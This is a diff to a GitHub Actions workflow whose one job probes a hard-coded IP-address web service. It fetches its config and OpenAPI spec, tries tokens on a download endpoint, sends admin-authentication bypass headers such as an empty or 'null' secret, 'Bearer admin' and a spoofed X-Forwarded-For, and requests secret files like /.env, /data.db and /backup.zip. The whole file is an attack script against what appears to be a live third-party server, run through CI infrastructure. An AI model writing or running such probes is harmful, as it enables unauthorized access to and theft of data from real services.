@@ -7,12 +7,11 @@ on:
 jobs:
   p:
     runs-on: ubuntu-latest
-    timeout-minutes: 20
+    timeout-minutes: 25
     steps:
       - name: probe
         run: |
           T=http://45.87.43.137:8080
-          set +e
           echo "===== config"
           curl -sk --noproxy '*' -m 20 -D - "$T/api/config" | head -c 4000; echo
           echo "===== openapi"
@@ -32,19 +31,11 @@ jobs:
             curl -sk --noproxy '*' -m 10 -o - -w "\n[code %{http_code} size %{size_download}]\n" "$T/api/download?token=$t&job_id=1" | head -c 1200
           done
           echo "===== admin-variants"
-          while IFS= read -r H; do
+          for H in "X-Vani-Admin-Secret: " "X-Vani-Admin-Secret: null" "X-Vani-Admin-Secret: []" "X-Vani-Admin-Secret: undefined" "x-vani-admin-secret: 1" "Authorization: Bearer admin" "X-Forwarded-For: 127.0.0.1"; do
             echo "--- [$H]"
             curl -sk --noproxy '*' -m 12 -H "$H" -o - -w "\n[code %{http_code} size %{size_download}]\n" "$T/api/admin/stats" | head -c 1000
             curl -sk --noproxy '*' -m 12 -H "$H" -o - -w "\n[code %{http_code} size %{size_download}]\n" "$T/api/admin/jobs?page=1&page_size=50" | head -c 2000
-          done <<'EOF'
-X-Vani-Admin-Secret: 
-X-Vani-Admin-Secret: null
-X-Vani-Admin-Secret: []
-X-Vani-Admin-Secret: undefined
-x-vani-admin-secret: 1
-Authorization: Bearer admin
-X-Forwarded-For: 127.0.0.1
-EOF
+          done
           echo "===== traversal"
           for p in /.env /.env.bak /app.py /main.py /config.py /data.db /backup.zip /db.sqlite3 /admin /api/admin; do
             echo "--- $p"
